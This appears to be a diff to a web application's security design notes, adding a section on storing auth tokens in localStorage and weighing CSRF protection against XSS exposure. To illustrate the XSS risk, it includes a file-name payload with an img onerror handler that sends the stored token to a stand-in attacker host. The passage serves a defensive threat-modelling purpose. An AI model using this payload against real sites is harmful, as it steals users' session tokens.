@@ -234,7 +234,20 @@ The password itself will be hashed and saved into memory.
     An approach is to have one short TTL `access token` (15 mins) and a longer TTL `refresh token` (8 hours). 
     If the front end browser receives 401, it will automatically check if the `refresh token` is still valid and if so, send an refresh api call (e.g, /api/auth/refresh), which carries the `refresh token`, the backend will validate that refresh token and issue a new `access token`.
     It goes without saying that when the refresh token itself is also expired, then user need to log out and log back in.
-- **CSRF**: This threat is prevented in this design. CSRF is a security vulnerability where the bad faith actor manipulates the victim browser into making state changing action on a website where the victim has already been authenticated. 
+    
+  **Design Choice:**
+  - In this design, the token is created by the backend API, and then received by the React front end and stored in localstorage.
+  The benefit of this design are: the token is deliberately loaded into the header bearer for each subsequent api call. Hence, it removes the threat of CSRF.
+  Also, the token is persistent in local storage. Thus, in the event of page refresh, the token would still be there.
+  - Trade off: since the token is stored in local storage, any JavaScript running in the page can read it. This is potentially an attack vector for XSS.
+  If we have a malicious file name `<img src=x onerror="fetch('https://bad-faith-actors.xxx?token='+localStorage.getItem('token'))">.txt`
+  Browser returns it as `{ "name": "<img src=...>" }`
+  - Frontend renders, and browser executes it. The token ends up getting stolen.
+  **However**, in our application, we do not enable the users to create/modify files. This attack vector is neutralized. localstorage is safe here.
+  In addition, regarding XSS from URL or filter input, React escapes special characters like < and > before loading them into the page.
+  Hence, the browser sees it as text to display, not code to run. This threat therefore is low risk.
+
+- **CSRF**: This threat is prevented in this design. CSRF is a security vulnerability where the malicious actor manipulates the victim browser into making state changing action on a website where the victim has already been authenticated. 
 The attack vector is to exploit automatic browser authorization (e.g, with cookies).
 In this design, our authentication mechanism is based on the token being retrieved from local storage and then manually attached into the headers of the request. The attacker can not make the browser automatically do this. Therefore, the CSRF threat is prevented.
 - **Token phishing prevention**: all network traffic must be done with https. In addition, the `access tokens` are set up to be short live. Hence, if one them got compromised, the potential damage will be limited.
